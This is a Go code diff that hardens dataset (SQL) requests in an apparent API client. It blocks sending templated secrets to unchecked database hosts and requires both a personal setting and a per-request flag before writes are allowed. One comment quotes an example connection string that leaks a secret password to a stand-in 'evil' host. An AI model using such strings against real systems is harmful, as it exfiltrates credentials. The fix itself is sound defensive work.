@@ -67,6 +67,9 @@ func (x *execution) sendDataset(ctx context.Context, post []HookRef) {
 	if !ok {
 		return
 	}
+	if isNetworkDriver(b.query.Driver) && !x.checkSecretDestination(b.query.Server, b.query.Params...) {
+		return
+	}
 	x.emitDatasetSent(b)
 	res, err := x.r.datasetRunner().Run(ctx, b.query)
 	if ctx.Err() != nil {
@@ -88,6 +91,13 @@ func (x *execution) sendDataset(ctx context.Context, post []HookRef) {
 		x.save()
 		x.checkSchemas()
 	}
+}
+
+// isNetworkDriver is true for the drivers whose server is a host to connect to; the others name a file, which is no
+// host a secret could be sent to. Before: no dataset request was checked, so "postgres://u:{{secret.p}}@evil:5432/x"
+// sent the real password to any host.
+func isNetworkDriver(driver string) bool {
+	return driver == model.DriverPostgres || driver == model.DriverMySQL || driver == model.DriverMariaDB
 }
 
 func (x *execution) emitDatasetSent(b builtDataset) {
@@ -191,7 +201,7 @@ func writeHint(err error, readOnly bool) string {
 	if readOnly {
 		return ". The setting datasets.read_only is on: no dataset query may change data until it is turned off"
 	}
-	return ". To run statements that change data, turn on 'Allow this query to change data' on the request, or the setting datasets.allow_writes for all (Settings > Requests); both are off by default"
+	return ". To run statements that change data, turn on the setting datasets.allow_writes (Settings > Requests) and 'Allow this query to change data' on the request; both are off by default"
 }
 
 func isRequestMistake(err error) bool {
@@ -228,8 +238,10 @@ func (x *execution) renderDataset(lenient bool) (builtDataset, diag.List) {
 	b.query.Timeout = x.cfg.timeout
 	b.query.AllowOutsideRoot = x.cfg.datasetOutside
 	d := x.version.SQL()
-	// datasets.read_only wins over everything that allows a write.
-	b.query.AllowWrites = !x.cfg.datasetReadOnly && (x.cfg.datasetWrites || (d != nil && d.Writes))
+	// datasets.read_only wins over everything that allows a write. Writing needs the personal setting AND the
+	// request's own flag. Before: the flag alone was enough, so a cloned collection's `writes: true` turned writes on
+	// although "a collection cannot turn writes on".
+	b.query.AllowWrites = !x.cfg.datasetReadOnly && x.cfg.datasetWrites && d != nil && d.Writes
 	return b, diags
 }
 
@@ -301,7 +313,7 @@ func (r *Record) Rows() (count int, truncated bool) {
 	if r.Kind != KindDataset {
 		return 0, false
 	}
-	body, ok := r.Body.JSON.(map[string]any)
+	body, ok := r.Body.Parsed().(map[string]any)
 	if !ok {
 		return 0, false
 	}
